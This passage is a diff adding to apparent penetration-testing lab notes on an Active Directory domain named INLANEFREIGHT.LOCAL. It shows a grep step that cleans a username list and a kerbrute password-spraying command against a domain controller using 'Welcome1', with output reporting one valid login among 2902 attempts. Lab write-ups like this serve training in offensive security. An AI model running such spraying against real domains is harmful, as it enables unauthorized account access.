@@ -401,3 +401,21 @@ SMB         172.16.7.3      445    DC01             INLANEFREIGHT.LOCAL\Guest   
 ```
 grep -oP 'INLANEFREIGHT\.LOCAL\\\K\S+' usernames.txt > usernames2.txt
 ```
+
+```
+kerbrute passwordspray -d INLANEFREIGHT.LOCAL --dc 172.16.7.3 usernames2.txt Welcome1
+
+    __             __               __     
+   / /_____  _____/ /_  _______  __/ /____ 
+  / //_/ _ \/ ___/ __ \/ ___/ / / / __/ _ \
+ / ,< /  __/ /  / /_/ / /  / /_/ / /_/  __/
+/_/|_|\___/_/  /_.___/_/   \__,_/\__/\___/                                        
+
+Version: dev (9cfb81e) - 11/30/26 - Ronnie Flathers @ropnop
+
+2026/11/30 08:31:13 >  Using KDC(s):
+2026/11/30 08:31:13 >   172.16.7.3:88
+
+2026/11/30 08:31:26 >  [+] VALID LOGIN:  BR086@INLANEFREIGHT.LOCAL:Welcome1
+2026/11/30 08:31:26 >  Done! Tested 2902 logins (1 successes) in 13.672 seconds
+```
